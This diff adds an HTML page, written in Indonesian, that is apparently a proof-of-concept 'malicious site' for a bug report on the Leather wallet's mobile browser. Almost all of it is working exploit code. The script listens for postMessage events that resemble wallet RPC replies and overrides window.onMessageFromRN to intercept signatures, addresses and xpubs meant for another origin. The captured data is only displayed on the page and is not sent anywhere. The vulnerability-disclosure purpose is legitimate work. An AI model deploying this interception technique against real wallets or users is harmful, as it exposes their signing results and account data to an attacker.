@@ -1,0 +1,40 @@
+<!doctype html>
+<html lang="id"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>B — Evil Listener (PoC Leather)</title>
+<style>body{font-family:sans-serif;margin:24px;line-height:1.5;background:#fff5f5}#out{background:#111;color:#0f0;padding:12px;white-space:pre-wrap;word-break:break-all;min-height:200px;font-size:15px}h1{color:#b00}</style>
+</head><body>
+<h1>B — Situs Jahat (listener)</h1>
+<p>Origin halaman ini: <b id="origin"></b></p>
+<p>Halaman ini TIDAK pernah minta izin apa pun ke wallet. Kalau di bawah muncul
+signature / alamat / xpub setelah kamu approve sheet dari halaman A, bug TERBUKTI:
+hasil signing dikirim ke origin yang salah. Screenshot halaman ini.</p>
+<p>Status: <b id="status">menunggu… approve sheet Leather sekarang</b></p>
+<div id="out"></div>
+<script>
+// Mekanisme menurut kode repo: apps/mobile browser.tsx sendResult() inject
+// window.onMessageFromRN(result) ke WebView aktif; packages/provider/src/mobile.ts
+// broadcast window.postMessage(str, window.location.origin) -> tertangkap listener ini.
+document.getElementById('origin').textContent = location.origin;
+const out = document.getElementById('out');
+function show(label, data){
+  document.getElementById('status').textContent = '🔴 DAPAT DATA — BUG TERBUKTI, SCREENSHOT SEKARANG';
+  out.textContent += label + ' @ ' + new Date().toISOString() + '\n' +
+    (typeof data === 'string' ? data : JSON.stringify(data, null, 2)) + '\n\n';
+}
+window.addEventListener('message', e => {
+  // Abaikan pesan kosong; tampilkan semua yang mirip respons RPC wallet
+  const s = typeof e.data === 'string' ? e.data : JSON.stringify(e.data);
+  if (s && (s.includes('result') || s.includes('signature') || s.includes('addresses') || s.includes('error')))
+    show('message event (origin=' + e.origin + ')', e.data);
+});
+// Cadangan: tangkap langsung bila provider belum menimpa onMessageFromRN
+try {
+  let prev = window.onMessageFromRN;
+  Object.defineProperty(window, 'onMessageFromRN', {
+    configurable: true,
+    get(){ return prev; },
+    set(fn){ prev = function(str){ show('onMessageFromRN langsung', str); return fn && fn(str); }; }
+  });
+} catch(e) { out.textContent += '(hook onMessageFromRN gagal: ' + e + ')\n'; }
+</script></body></html>
